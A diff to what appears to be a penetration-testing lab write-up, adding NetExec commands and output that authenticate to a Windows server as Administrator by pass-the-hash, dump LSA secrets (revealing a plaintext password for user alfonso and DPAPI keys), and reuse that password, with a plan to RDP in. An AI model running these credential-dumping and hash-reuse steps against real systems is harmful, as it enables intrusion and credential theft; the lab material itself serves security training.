@@ -540,8 +540,17 @@ old/hex : b696c77e178a0cdd8c39c20aa2912444a2e44dc2095946c07f95ea11cb7fcb72ec2e5a
 I can also get the password for `alfonso`
 
 ```python
-
+❯❯❯ nxc smb winserver01.hs -u 'Administrator' -H '4366ec0f86e29be2a4a5e87a1ba922ec' --lsa
+SMB         10.1.28.11      445    WINSERVER01      [*] Windows Server 2022 Build 20348 x64 (name:WINSERVER01) (domain:Winserver01) (signing:False) (SMBv1:False)
+SMB         10.1.28.11      445    WINSERVER01      [+] Winserver01\Administrator:4366ec0f86e29be2a4a5e87a1ba922ec (Pwn3d!)
+SMB         10.1.28.11      445    WINSERVER01      [*] Dumping LSA secrets
+SMB         10.1.28.11      445    WINSERVER01      WINSERVER01\alfonso:D2RE6xBc2pBO
+SMB         10.1.28.11      445    WINSERVER01      dpapi_machinekey:7449717a610f1c7789a0877213aeab37833c647b
+SMB         10.1.28.11      445    WINSERVER01      dpapi_userkey:dc28234342ad106e071b390a92cf9dd573f15f3f
+SMB         10.1.28.11      445    WINSERVER01      [+] Dumped 2 LSA secrets to /home/kali/.nxc/logs/lsa/WINSERVER01_10.1.28.11_2026-12-27_202409.secrets and /home/kali/.nxc/logs/lsa/WINSERVER01_10.1.28.11_2026-12-27_202409.cached
 ```
+
+Or with nxc
 
 ```python
 ❯❯❯ nxc smb winserver01.hs -u 'alfonso' -p 'D2RE6xBc2pBO'      
@@ -550,6 +559,8 @@ SMB         10.1.28.11      445    WINSERVER01      [+] Winserver01\alfonso:D2RE
 ```
 
 As seen here the stored cred is for alfonso
+
+Now i need to answer the last question in the lab, to do this ill try to RDP as `alfonso`
 
 
 
